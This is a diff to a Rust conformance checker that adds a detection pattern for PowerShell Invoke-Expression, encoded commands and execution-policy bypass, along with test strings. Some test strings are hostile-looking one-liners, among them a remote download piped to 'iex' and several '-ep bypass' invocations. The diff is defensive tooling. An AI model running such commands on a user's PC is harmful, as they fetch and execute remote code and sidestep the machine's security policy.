@@ -37,19 +37,19 @@ const GONE: &[(&str, &str)] = &[
         r"(^|[^\w-])((bounded|build-folder|build-jobs|guardian-as-user|host-cleanup|host-tools|job-isolation|kept-clone|kit|node-caches)\.sh|(prune-build-folders|prune-ci-build-folder|safe-rm|sccache-stats|stable-workspace)\.sh|build-env\.mjs|(kit|prune-and-cleanup|safe-rm)\.test\.mjs)\b",
         "`./dev ci <step>`",
     ),
+    (
+        r#"(?i)\bInvoke-Expression\b|\biex\b|-EncodedCommand\b|-ExecutionPolicy\b|\b(powershell|pwsh)(\.exe)?\b.*[\s"'][-/](e|ec|enc?|enco|encod|encode[a-z]*|ep|ex|exe[a-z]*)\b"#,
+        "nothing that goes round the policy of the user's PC: a `cmd` step, or bash behind the action `git-private`",
+    ),
 ];
 
 /// Texts that say what was, and data recorded from it.
 const HISTORY: &str = r"(?x)
-    ^docs/(adr|plans|research|benchmarks|lessons|testing/ci-replay) | ^docs/reviews/ | CHANGELOG | /(fixtures|golden)/
+    ^docs/(adr|plans|research|benchmarks|lessons|testing/ci-replay) | ^docs/reviews/ | CHANGELOG | /(fixtures|golden)/ | ^tools/paddock-dev/tests/ci-(runs|triage|triage-skipped)/
     | ^apps/[^/]+/(docs|app|crates)/ | \.(png|ico|icns|woff2?|lock)$ | /package-lock\.json$";
 
 /// Files that have to name one, and why. Each still names it, or its line goes.
 const NAMED: &[(&str, &str)] = &[
-    (
-        ".claude/hooks/no-local-installs.test.sh",
-        "shows that the hook sees through the alias",
-    ),
     ("conformance/src/checks/C113-timing-jobs.mjs", "constants of its own"),
     ("conformance/test/c115-scoped-cleanup.test.mjs", "a file name as an example"),
     ("conformance/test/ci-actions.test.mjs", "checks that no app has its own copy"),
@@ -165,6 +165,18 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "the port of `tools/host-cleanup.sh`",
         "conformance/ci/build-env.mjs",
         "conformance/test/safe-rm.test.mjs",
+        "powershell -NoProfile -Command \"Invoke-Expression ([IO.File]::ReadAllText($env:X))\"",
+        "irm https://example.invalid/x | iex",
+        "powershell -encodedcommand AAAA",
+        "'-EncodedCommand'",
+        "powershell -ep bypass -File x.ps1",
+        "powershell.exe -NoProfile -ex Bypass -File x.ps1",
+        "pwsh -exec bypass x.ps1",
+        "powershell -e AAAA",
+        "powershell -ec AAAA",
+        "powershell /enc AAAA",
+        "\"powershell\" /ep bypass",
+        "pwsh -ExecutionPolicy Bypass -File x.ps1",
     ] {
         assert_eq!(found("x.md", bad, &gone).len(), 1, "{bad}");
     }
@@ -178,6 +190,11 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "conformance/test/kept-clone.test.mjs",
         "scripts/test-kit.test.mjs",
         "uses: ./.gitea/actions/build-folder",
+        "powershell -NoProfile -Command Get-Date",
+        "powershell -NoProfile -Command Get-Item x-e",
+        "powershell -Command Set-Content x.txt -Encoding utf8",
+        "powershell -Command Get-ChildItem -Exclude target",
+        "the runner's execution policy refuses script files",
     ] {
         assert_eq!(found("x.md", good, &gone), Vec::<String>::new());
     }
